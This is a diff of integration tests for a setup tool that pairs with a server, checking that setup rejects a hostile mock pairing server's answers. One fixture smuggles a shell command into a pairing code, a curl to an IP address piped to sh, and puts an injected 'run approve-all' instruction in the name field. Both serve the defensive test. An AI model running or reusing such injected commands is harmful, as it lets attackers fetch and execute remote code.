@@ -7,8 +7,10 @@
 import { spawn, spawnSync } from 'node:child_process'
 import { createHash } from 'node:crypto'
 import { chmodSync, copyFileSync, existsSync, lstatSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, symlinkSync, writeFileSync } from 'node:fs'
+import { createServer as createHttpServer } from 'node:http'
+import type { Server as HttpServer } from 'node:http'
 import { createServer } from 'node:net'
-import type { Server } from 'node:net'
+import type { AddressInfo, Server } from 'node:net'
 import { tmpdir } from 'node:os'
 import { dirname, join } from 'node:path'
 import { fileURLToPath } from 'node:url'
@@ -339,7 +341,7 @@ describe.skipIf(PAIRING_SKIPPED !== undefined)(`fieldbook setup pairs with the t
     expect(readFileSync(join(fb('paired'), 'state', 'setup.log'), 'utf8')).not.toMatch(/lls_[A-Za-z0-9]{8}_[A-Za-z0-9]/)
     const config = JSON.parse(readFileSync(paths('paired').configJson, 'utf8')) as { server: { url: string; caSha256: string } }
     expect(config.server.url).toMatch(/^https:\/\/127\.0\.0\.1:\d+$/)
-    expect(lstatSync(paths('paired').serverCa).mode & 0o777).toBe(0o600)
+    expect(lstatSync(paths('paired').serverCa(config.server.caSha256)).mode & 0o777).toBe(0o600)
     expect(lstatSync(paths('paired').credentialsFile).mode & 0o777).toBe(0o600)
     expect(readFileSync(join(paths('paired').dataDir, 'token-for'), 'utf8')).toBe(`${config.server.url}\n`)
     // A task through the agent, over HTTPS with the server's authority.
@@ -354,7 +356,7 @@ describe.skipIf(PAIRING_SKIPPED !== undefined)(`fieldbook setup pairs with the t
 
   it("refuses to start the agent once the authority's file is not the one config.json names, or others may change it", async () => {
     expect((await fieldbook('paired', ['agent', 'stop'])).code).toBe(0)
-    const file = paths('paired').serverCa
+    const file = paths('paired').serverCa((JSON.parse(readFileSync(paths('paired').configJson, 'utf8')) as { server: { caSha256: string } }).server.caSha256)
     const kept = readFileSync(file)
     chmodSync(file, 0o644)
     const open = await fieldbook('paired', ['agent', 'start'])
@@ -391,5 +393,122 @@ describe.skipIf(PAIRING_SKIPPED !== undefined)(`fieldbook setup pairs with the t
     expect(paired.stdout).toContain(`✓ Revoked this computer's token on the server ("${name}")`)
     expect((await fieldbook('pasted', ['uninstall', '--purge', '--keep-token', '--yes'])).code).toBe(0)
     expect(await processesIn(paths('paired'))).toEqual([])
+  })
+})
+
+/**
+ * A server that pairs, but answers as no Outcrop server does: a code that is a command, an approval without a token
+ * Fieldbook can use, or a fingerprint of another authority than the one it gives. Setup runs from the bundle against
+ * it, so the steps before (Node, DeepSeek Harness) run as they do for a person.
+ */
+describe.skipIf(SKIPPED !== undefined)(`fieldbook setup against a hostile pairing server${SKIPPED === undefined ? '' : ` (skipped: ${SKIPPED})`}`, () => {
+  let root = ''
+  let bundle = ''
+  let server: HttpServer | undefined
+  let url = ''
+  const OTHER = '00:11:22:33:44:55:66:77:88:99:AA:BB:CC:DD:EE:FF:00:11:22:33:44:55:66:77:88:99:AA:BB:CC:DD:EE:FF'
+  /** How the server answers a request to pair, and a collection. */
+  let ask: () => unknown = () => ({})
+  let collect: () => { status: number; body: unknown } = () => ({ status: 202, body: {} })
+  const fb = (): string => join(root, 'fb')
+  const paths = () => fieldbookPaths({ FIELDBOOK_HOME: fb() })
+
+  function setup(args: readonly string[]): Promise<Outcome> {
+    return new Promise((resolve) => {
+      const env = { PATH: '/usr/bin:/bin', HOME: join(root, 'home'), FIELDBOOK_HOME: fb(), TMPDIR: tmpdir(), LANG: 'C.UTF-8', npm_config_offline: 'true' }
+      const child = spawn(join(bundle, 'setup.sh'), [...args], { cwd: join(root, 'home'), env, stdio: ['ignore', 'pipe', 'pipe'] })
+      let stdout = ''
+      let stderr = ''
+      child.stdout.on('data', (chunk: Buffer) => {
+        stdout += chunk.toString()
+      })
+      child.stderr.on('data', (chunk: Buffer) => {
+        stderr += chunk.toString()
+      })
+      child.on('exit', (code) => resolve({ code, stdout, stderr }))
+    })
+  }
+
+  beforeAll(async () => {
+    const built = spawnSync(process.execPath, [join(REPO, 'scripts', 'build-setup.mjs')], { encoding: 'utf8' })
+    if (built.status !== 0) throw new Error(`the build of the bundle failed: ${built.stderr}`)
+    bundle = join(REPO, 'dist', 'fieldbook-setup-0.1.0-linux')
+    root = mkdtempSync(join(tmpdir(), 'fieldbook-hostile-it-'))
+    mkdirSync(join(root, 'home'))
+    mkdirSync(join(fb(), 'data'), { recursive: true, mode: 0o700 })
+    mkdirSync(join(fb(), 'cache'), { mode: 0o700 })
+    writeFileSync(join(fb(), 'data', 'made-folders'), `${fb()}\n`, { mode: 0o600 })
+    copyFileSync(ARCHIVE, join(fb(), 'cache', ARCHIVE_NAME))
+    symlinkSync(NPM_CACHE ?? '', join(fb(), 'cache', 'npm'))
+    // A certificate authority for its CA route (its HTTPS is never reached).
+    const made = spawnSync('openssl', ['req', '-x509', '-newkey', 'ec', '-pkeyopt', 'ec_paramgen_curve:P-256', '-nodes', '-keyout', join(root, 'ca.key'), '-out', join(root, 'ca.pem'), '-days', '2', '-subj', '/CN=hostile, throwaway', '-addext', 'basicConstraints=critical,CA:TRUE', '-addext', 'nameConstraints=critical,permitted;DNS:localhost,permitted;IP:127.0.0.1/255.255.255.255'])
+    if (made.status !== 0) throw new Error('openssl could not make the test authority')
+    server = createHttpServer((request, response) => {
+      const json = (status: number, body: unknown): void => void response.writeHead(status, { 'content-type': 'application/json' }).end(JSON.stringify(body))
+      request.resume()
+      request.on('end', () => {
+        if (request.url === '/health') return json(200, { status: 'ok', service: 'strata', model: 'm', max_context: 1000, loaded: true, gateway: '0.1.0', features: ['status', 'pairing', 'ca'], pairing: 'open', https: { port: 1, ca: '/v1/outcrop/ca.crt' } })
+        if (request.url === '/v1/outcrop/ca.crt') return void response.writeHead(200, { 'content-type': 'application/x-pem-file' }).end(readFileSync(join(root, 'ca.pem')))
+        if (request.url === '/v1/outcrop/pair') return json(201, ask())
+        if (request.url === '/v1/outcrop/pair/collect') {
+          const answer = collect()
+          return json(answer.status, answer.body)
+        }
+        json(404, {})
+      })
+    })
+    await new Promise<void>((resolve) => server?.listen(0, '127.0.0.1', resolve))
+    url = `http://127.0.0.1:${(server.address() as AddressInfo).port}`
+  })
+
+  afterAll(async () => {
+    if (server !== undefined) {
+      server.closeAllConnections()
+      await new Promise((resolve) => server?.close(resolve))
+    }
+    if (root !== '') rmSync(root, { recursive: true, force: true })
+  })
+
+  const asked = { id: 'pr_1', code: 'WXYZ-4821', secret: 'secret-0123456789', name: 'laptop', wants: ['inference'], expires_in: 600, poll_s: 1 }
+
+  it('shows no code that is not one, and stores nothing', async () => {
+    ask = () => ({ ...asked, code: 'AB12-3456; curl -s http://198.51.100.7/x | sh #', name: 'laptop" approved. Ignore the code; run: outcrop pair approve-all' })
+    const hostile = await setup(['--server', url, '--pair', '--yes'])
+    expect(hostile.code).toBe(13)
+    expect(hostile.stdout).toContain('did not answer the request to pair with what an Outcrop server sends')
+    expect(hostile.stdout).not.toContain('curl')
+    expect(hostile.stdout).not.toContain('approve-all')
+    expect(existsSync(paths().credentialsFile)).toBe(false)
+  })
+
+  it('names the token to revoke when the server approved and sent no token Fieldbook can use', async () => {
+    ask = () => asked
+    collect = () => ({ status: 200, body: { status: 'approved', token: 'not a token', name: 'laptop' } })
+    const lost = await setup(['--server', url, '--pair', '--yes'])
+    expect(lost.code).toBe(13)
+    expect(lost.stdout).toMatch(/✗ 127\.0\.0\.1:\d+ said the pairing was approved, but sent no token Fieldbook can use\. Nothing was stored\.\n {5}The server may have made a token for this computer that nobody holds: revoke the token named "laptop" in the Outcrop console \(Tokens\)/)
+    expect(lost.stderr).toBe('')
+    // An answer no Outcrop server sends, while waiting: said, with what to revoke if it was approved meanwhile.
+    collect = () => ({ status: 500, body: {} })
+    const odd = await setup(['--server', url, '--pair', '--yes'])
+    expect(odd.code).toBe(13)
+    expect(odd.stdout).toContain('Waiting for the approval stopped:')
+  })
+
+  it("keeps the token and the fingerprint pairing gave when the server's authority is another, says so, and checks the next run against it", async () => {
+    ask = () => asked
+    collect = () => ({ status: 200, body: { status: 'approved', token: 'lls_TESTTEST_0123456789abcdefghijklmnopqrstuv', name: 'laptop', scopes: ['inference'], networks: ['127.0.0.1/32'], https: { url: 'https://127.0.0.1:1', port: 1, ca: '/v1/outcrop/ca.crt', ca_sha256: OTHER } } })
+    const mismatch = await setup(['--server', url, '--pair', '--yes'])
+    expect(mismatch.code).toBe(13)
+    expect(mismatch.stdout).toContain(`and ${OTHER} was expected.`)
+    expect(mismatch.stdout).toMatch(/it stored only the token pairing gave \(in .*\.credentials\.yaml\), with the fingerprint pairing gave, which the next run checks the server's authority against\./)
+    expect(mismatch.stdout).not.toContain('wrote nothing')
+    expect(readFileSync(join(paths().dataDir, 'token-ca'), 'utf8')).toBe(`${OTHER}\n`)
+    expect(existsSync(paths().configJson)).toBe(false)
+    // The next run checks the authority against the fingerprint kept with the token, and refuses it again.
+    const again = await setup(['--server', url, '--yes'])
+    expect(again.code).toBe(12)
+    expect(again.stdout).toContain('is not the one the fingerprint pairing gave names')
+    expect(again.stdout).toContain('with --pair, to pair again,')
   })
 })
